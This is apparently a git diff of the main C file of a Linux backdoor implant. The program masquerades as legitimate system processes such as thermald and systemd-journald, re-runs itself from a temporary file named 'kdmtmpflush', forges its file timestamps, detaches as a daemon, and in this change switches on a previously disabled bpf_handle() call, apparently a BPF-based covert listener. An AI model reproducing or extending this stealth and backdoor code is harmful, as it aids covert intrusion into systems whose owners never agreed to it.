@@ -2,12 +2,15 @@
 #include "stealth.h"
 #include "handle.h"
 
-#include <stdio.h>
 #include <stdlib.h>
+#include <stdio.h>
 #include <unistd.h>
 #include <signal.h>
 #include <sys/wait.h>
 #include <fcntl.h>
+
+int g_argc = 0;
+char** g_argv = NULL;
 
 int current_pid = 0;
 
@@ -37,6 +40,8 @@ static void sig_child(int signo) {
 }
 
 int main(int argc, char *argv[]) {
+    g_argc = argc;
+    g_argv = argv;
     char* self[] = {
         "/usr/bin/thermald --systemd --dbus-enable --adaptive",
         "/usr/lib/systemd/systemd-journald",
@@ -51,9 +56,9 @@ int main(int argc, char *argv[]) {
         return 0;
     }
 
-    if (argc == 1) {
+    if (g_argc == 1) {
 
-        if (exec_on_temp(argv[0], "kdmtmpflush") == 0) {
+        if (exec_on_temp(g_argv[0], "kdmtmpflush") == 0) {
             _exit(0);
         }
 
@@ -62,12 +67,12 @@ int main(int argc, char *argv[]) {
 
     srand(time(NULL));
 
-    set_custom_time(argv[0], FILE_AM_TIME, FILE_AM_TIME);
+    set_custom_time(g_argv[0], FILE_AM_TIME, FILE_AM_TIME);
 
 #ifdef PROCESS_NAME
-    set_process_name(argc, argv, PROCESS_NAME);
+    set_process_name(g_argc, g_argv, PROCESS_NAME);
 #else
-    set_process_name(argc, argv, self[rand()%sizeof(self)/sizeof(self[0])]);
+    set_process_name(g_argc, g_argv, self[rand()%sizeof(self)/sizeof(self[0])]);
 #endif
 
     if (fork()) {
@@ -82,11 +87,7 @@ int main(int argc, char *argv[]) {
     signal(SIGCHLD, SIG_IGN);
     setsid();
 
-    // bpf_handle();
-
-    while (1) {
-        sleep(1);
-    }
+    bpf_handle();
 
     return 0;
 }
